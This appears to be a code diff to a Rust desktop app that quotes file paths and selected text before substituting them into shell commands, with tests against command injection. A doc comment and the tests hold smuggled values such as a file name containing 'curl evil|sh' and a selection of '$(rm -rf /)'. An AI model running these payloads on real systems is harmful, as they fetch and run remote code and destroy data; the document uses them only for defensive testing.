@@ -63,6 +63,14 @@ impl ShellChoice {
             .unwrap_or_default()
     }
 
+    /// Whether the shell reads single quotes as quoting, which every choice except `cmd.exe` does.
+    fn posix_quotes(self) -> bool {
+        match self.shell() {
+            Ok(s) => !s.program.eq_ignore_ascii_case("cmd"),
+            Err(_) => true,
+        }
+    }
+
     fn shell(self) -> Result<Shell, String> {
         match self {
             ShellChoice::System => Ok(Shell::system()),
@@ -151,24 +159,72 @@ fn write_utf8(buf: &TextBuf, range: Range<u64>, w: &mut dyn Write) -> std::io::R
 }
 
 /// `{file}`, `{dir}`, `{line}`, `{col}` and `{selection}` in a tool's command.
+///
+/// The words that come out of the document — its path and the selected text — are quoted, because
+/// the shell re-reads the line and a file named `x"; curl evil|sh #.log` would otherwise run what
+/// its name says under a tool the person trusts. A placeholder already inside quotes is left as
+/// written, since the author quoted it themselves and quoting twice puts the quotes in the argument.
 pub fn expand(
     command: &str,
     file: Option<&std::path::Path>,
     line: u64,
     col: u64,
     selection: &str,
+    posix: bool,
 ) -> String {
     let path = file.map(file::display_path).unwrap_or_default();
     let dir = file
         .and_then(|f| f.parent())
         .map(file::display_path)
         .unwrap_or_default();
-    command
-        .replace("{file}", &path)
-        .replace("{dir}", &dir)
-        .replace("{line}", &line.to_string())
-        .replace("{col}", &col.to_string())
-        .replace("{selection}", selection)
+    let mut out = String::with_capacity(command.len());
+    let mut rest = command;
+    while let Some(i) = rest.find('{') {
+        out.push_str(&rest[..i]);
+        let after = &rest[i + 1..];
+        let Some((name, remainder)) = after.split_once('}') else {
+            out.push('{');
+            rest = after;
+            continue;
+        };
+        // Only the text from the document is quoted; a number needs no quoting wherever it lands.
+        let word = match name {
+            "file" => Some(std::borrow::Cow::Borrowed(path.as_str())),
+            "dir" => Some(std::borrow::Cow::Borrowed(dir.as_str())),
+            "selection" => Some(std::borrow::Cow::Borrowed(selection)),
+            "line" => Some(std::borrow::Cow::Owned(line.to_string())),
+            "col" => Some(std::borrow::Cow::Owned(col.to_string())),
+            _ => None,
+        };
+        match word {
+            Some(v) => {
+                let plain = matches!(name, "line" | "col") || out.ends_with(['"', '\'']);
+                let word = if plain {
+                    v.into_owned()
+                } else {
+                    quote_shell(&v, posix)
+                };
+                out.push_str(&word);
+                rest = remainder;
+            }
+            None => {
+                out.push('{');
+                rest = after;
+            }
+        }
+    }
+    out.push_str(rest);
+    out
+}
+
+/// `s` as one argument to `sh` (single quotes, which hold everything except a quote of its own) or
+/// to `cmd.exe` (double quotes, where a literal one is written twice).
+fn quote_shell(s: &str, posix: bool) -> String {
+    if posix {
+        format!("'{}'", s.replace('\'', r"'\''"))
+    } else {
+        format!("\"{}\"", s.replace('"', "\"\""))
+    }
 }
 
 impl VerilumeApp {
@@ -463,7 +519,8 @@ impl VerilumeApp {
             .and_then(|r| r.ok())
             .unwrap_or_default();
         let path = d.unpacked_from.as_deref().or(d.path.as_deref());
-        let command = expand(&tool.command, path, line + 1, col, &selection);
+        let posix = self.run_cmd.shell.posix_quotes();
+        let command = expand(&tool.command, path, line + 1, col, &selection, posix);
         let shell = match self.run_cmd.shell.shell() {
             Ok(s) => s,
             Err(e) => {
@@ -555,14 +612,45 @@ mod tests {
                 Some(p),
                 12,
                 5,
-                "x"
+                "x",
+                true
             ),
-            "code -g \"/logs/app.log:12:5\" # /logs x"
+            "code -g \"/logs/app.log:12:5\" # '/logs' 'x'"
         );
         assert_eq!(
             ShellChoice::from_id(ShellChoice::Wsl.id()),
             ShellChoice::Wsl
         );
         assert_eq!(ShellChoice::from_id("nope"), ShellChoice::System);
+    }
+
+    #[test]
+    fn a_file_name_is_one_argument_and_not_a_command() {
+        let p = std::path::Path::new("/tmp/x\"; curl evil|sh #.log");
+        assert_eq!(
+            expand("wc -l {file}", Some(p), 1, 1, "", true),
+            "wc -l '/tmp/x\"; curl evil|sh #.log'"
+        );
+        assert_eq!(
+            expand("wc -l {file}", Some(p), 1, 1, "", false),
+            "wc -l \"/tmp/x\"\"; curl evil|sh #.log\""
+        );
+        // The selected text is the same vector with no filename trickery at all.
+        assert_eq!(
+            expand(
+                "grep -f - {file} # {selection}",
+                Some(p),
+                1,
+                1,
+                "$(rm -rf /)",
+                true
+            ),
+            "grep -f - '/tmp/x\"; curl evil|sh #.log' # '$(rm -rf /)'"
+        );
+        // A placeholder the author quoted themselves is filled in as written.
+        assert_eq!(
+            expand("head -20 '{file}'", Some(p), 1, 1, "", true),
+            "head -20 '/tmp/x\"; curl evil|sh #.log'"
+        );
     }
 }
